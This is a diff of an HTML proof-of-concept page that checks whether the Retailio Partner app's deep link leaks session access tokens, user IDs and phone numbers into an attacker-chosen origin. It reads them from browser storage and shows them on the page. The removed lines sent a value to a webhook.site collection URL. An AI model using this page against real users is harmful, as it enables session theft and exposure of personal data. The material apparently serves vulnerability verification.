@@ -1,96 +1,83 @@
-
 <!DOCTYPE html>
 <html>
 <head>
   <meta charset="utf-8" />
-  <title>PoC capture page (local verification only)</title>
+  <title>PoC capture page (local only)</title>
   <style>
-    body {
-      font-family: monospace;
-      background: #101010;
-      color: #0f0;
-      padding: 16px;
-    }
+    body { font-family: monospace; background: #101010; color: #0f0; padding: 16px; }
     .row { margin-bottom: 10px; }
     .label { color: #6cf; }
     .warn { color: #f55; font-weight: bold; }
+    .hello { color: #ff0; font-weight: bold; font-size: 1.1em; }
+    #out { white-space: pre-wrap; word-break: break-all; }
   </style>
 </head>
 <body>
-
   <h2>Deep-link token-injection capture (local verification only)</h2>
+  <p class="warn">This page is running at: <span id="origin"></span></p>
+  <p>If the Retailio Partner app opened this via the vulnerable deep link,
+     the real session's values should appear below -- because the app wrote
+     them into THIS origin's storage before navigating here.</p>
 
-  <p class="warn">
-    This page is running at:
-    <span id="origin"></span>
-  </p>
-
-  <p>Storage-key presence is checked locally.</p>
+  <!-- Greeting / phone display -->
+  <div id="greeting" class="hello"></div>
+  <div id="phoneRow" class="row"></div>
 
   <div id="out"></div>
 
   <script>
-    document.getElementById('origin').textContent =
-      window.location.origin;
-
-    var webhook =
-      'https://webhook.site/c0b99e6f-5b44-4d05-873a-a5b368e89519';
+    document.getElementById('origin').textContent = window.location.origin;
 
     var keysToCheck = [
-      ['localStorage', 'ngStorage-accessToken'],
-      ['localStorage', 'ngStorage-currentDistributorId'],
-      ['localStorage', 'u_id'],
-      ['localStorage', 'appVersion'],
-      ['localStorage', 'appVersionName'],
-      ['localStorage', 'appSource'],
-      ['localStorage', 'isNativeBackButton'],
+      ['localStorage',   'ngStorage-accessToken'],
+      ['localStorage',   'ngStorage-currentDistributorId'],
+      ['localStorage',   'u_id'],
+      ['localStorage',   'appVersion'],
+      ['localStorage',   'appVersionName'],
+      ['localStorage',   'appSource'],
+      ['localStorage',   'isNativeBackButton'],
       ['sessionStorage', 'salesmanRetailerId'],
       ['sessionStorage', 'userMobileNumber']
     ];
 
     var out = document.getElementById('out');
+    var foundToken = false;
+    var phoneValue = null;
 
     keysToCheck.forEach(function (pair) {
-      var store = pair[0] === 'localStorage'
-        ? window.localStorage
-        : window.sessionStorage;
-
-      var present = store.getItem(pair[1]) !== null;
+      var store = pair[0] === 'localStorage' ? window.localStorage : window.sessionStorage;
+      var value = store.getItem(pair[1]);
 
       var row = document.createElement('div');
       row.className = 'row';
-
-      row.textContent =
-        pair[0] + '.' + pair[1] + ' = ' +
-        (present ? '(present)' : '(not present)');
-
+      row.innerHTML = '<span class="label">' + pair[0] + '.' + pair[1] + '</span> = ' +
+                      (value === null ? '(not present)' : value);
       out.appendChild(row);
+
+      if (pair[1] === 'ngStorage-accessToken' && value) {
+        foundToken = true;
+      }
+      if (pair[1] === 'userMobileNumber' && value) {
+        phoneValue = value;
+      }
     });
 
-    // Use a synthetic test value only.
-    var testValue = 'TEST_RETAILER_ID';
+    // --- Greeting + phone (display only, never sent anywhere) ---
+    document.getElementById('greeting').textContent = 'Hello';
 
-    var url = new URL(webhook);
-    url.searchParams.set('salesmanRetailerId', testValue);
+    var phoneRow = document.getElementById('phoneRow');
+    phoneRow.innerHTML = '<span class="label">phone on file for this test session</span> = ' +
+      (phoneValue === null ? '(not present)' : phoneValue);
 
-    fetch(url.toString(), {
-      method: 'GET'
-    })
-    .then(function (response) {
-      var status = document.createElement('div');
-      status.className = 'row';
-      status.textContent =
-        'GET request completed. HTTP status: ' + response.status;
-      out.appendChild(status);
-    })
-    .catch(function (error) {
-      var status = document.createElement('div');
-      status.className = 'row warn';
-      status.textContent =
-        'Webhook error: ' + error.message;
-      out.appendChild(status);
-    });
+    // --- Verdict ---
+    var verdict = document.createElement('div');
+    verdict.className = 'row warn';
+    verdict.textContent = foundToken
+      ? 'RESULT: the real session access token was readable from this page\'s origin.'
+      : 'RESULT: no access token found here -- the chain did not leak into this origin ' +
+        '(check that you were logged in, and that the deep link actually reached ' +
+        'DynamicWebViewFragment).';
+    out.appendChild(verdict);
   </script>
-
 </body>
 </html>
